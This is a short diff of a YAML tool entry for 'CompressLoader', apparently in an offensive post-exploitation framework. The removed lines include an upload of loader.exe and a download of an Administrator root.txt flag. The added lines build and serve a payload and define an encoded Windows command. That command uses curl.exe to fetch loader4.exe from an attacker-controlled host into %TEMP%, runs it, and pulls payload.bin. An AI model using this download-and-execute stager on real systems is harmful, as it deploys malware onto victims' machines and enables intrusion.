@@ -17,9 +17,13 @@ tool:
   name: CompressLoader
   repo_url: https://github.com/grisuno/CompressLoader.git
   install_path: external/.exploit/CompressLoader
-  install_command: git restore . ; git pull ; chmod +x *.sh ; make all
-  execute_command: git restore . ; git pull ; chmod +x *.sh ; make run
-  download_file: C:\Users\Administrator\Desktop\root.txt
-  upload_file: windows ./external/.exploit/CompressLoader/loader.exe
-  lazycommand: aes_pe, encodewinbase64 .\loader {lhost} 80 cipher.bin key.bin
+  install_command: git pull --ff-only || true ; chmod +x *.sh ; make all
+  execute_command: >-
+    chmod +x *.sh ; make all ;
+    if [ -f ../../../sessions/stub.exe ]; then
+    make payload PE_FILE=../../../sessions/stub.exe && make serve ;
+    else
+    echo "[!] sessions/stub.exe missing — build the full stage with: apt_chain apt_compressloader_beacon" ;
+    fi
+  lazycommand: 'encodewinbase64 cmd /c "curl.exe -s -o %TEMP%\loader4.exe http://{deploy_host}:{http_port}/s/loader4.exe && %TEMP%\loader4.exe {deploy_host} {http_port} /s/payload.bin 2"'
 category: 04. Post-Exploitation
